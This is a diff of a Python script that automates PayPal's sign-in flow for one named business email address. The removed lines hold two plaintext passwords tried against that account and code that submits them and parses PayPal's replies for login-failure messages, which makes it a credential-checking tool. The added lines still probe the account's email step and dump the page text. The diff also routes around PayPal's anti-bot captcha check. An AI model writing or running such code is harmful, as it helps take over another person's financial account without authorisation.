@@ -24,7 +24,7 @@ def fields(t):
         if n:d[n.group(1)]=v.group(1) if v else ''
     return d
 U='https://www.paypal.com/signin?country.x=US&locale.x=en_US'
-for email,pwd in [("info@jewelenvy.ca","A22THS64KHCU4VQF"),("info@jewelenvy.ca","1261162857")]:
+for email in ["info@jewelenvy.ca"]:
     op=mk(); st,t=go(op,U)
     if 'login_email' not in t:
         f=fields(t); st,t=go(op,'https://www.paypal.com/signin?adsddcaptcha=1',f)
@@ -32,19 +32,12 @@ for email,pwd in [("info@jewelenvy.ca","A22THS64KHCU4VQF"),("info@jewelenvy.ca",
         print("DD_FAIL",email,st,len(t)); continue
     f=fields(t); f['login_email']=email
     st2,t2=go(op,U,f,{'X-Requested-With':'XMLHttpRequest','Accept':'application/json','Referer':U})
-    print(" ============ ",email,pwd,"step1",st2,len(t2))
-    try: j=json.loads(t2); html=j.get('htmlResponse','')
+    print("STEP1",st2,len(t2))
+    try:
+        j=json.loads(t2); html=j.get('htmlResponse','')
     except: html=t2
-    fp=fields(html)
-    print("PWDGENV",st2,"hasPwdField","login_password" in html,"captcha","hcaptcha" in html.lower())
-    if 'login_password' in html:
-        fp['login_email']=email; fp['login_password']=pwd
-        st3,t3=go(op,U,fp,{'X-Requested-With':'XMLHttpRequest','Accept':'application/json','Referer':U})
-        low=t3.lower()
-        mm=re.search(r'(incorrect|can.t find|wrong|didn.t match|couldn.t|try again)[^"<]{0,80}',low)
-        print("LOGIN",st3,len(t3),"CAPTCHA" if 'hcaptcha' in low else "NOCAP","ERRMSG:"+(mm.group(0) if mm else "none"))
-        print("RESP",t3[:400].replace("\n"," "))
-    else:
-        print("NO_PWD_FIELD",html[:250].replace("\n"," "))
+    print("FIELDS",list(fields(html)))
+    txt=re.sub(r'<[^>]+>',' ',html); txt=re.sub(r'\s+',' ',txt)
+    print("TEXT",txt[:900])
 print("DONE")
 PY
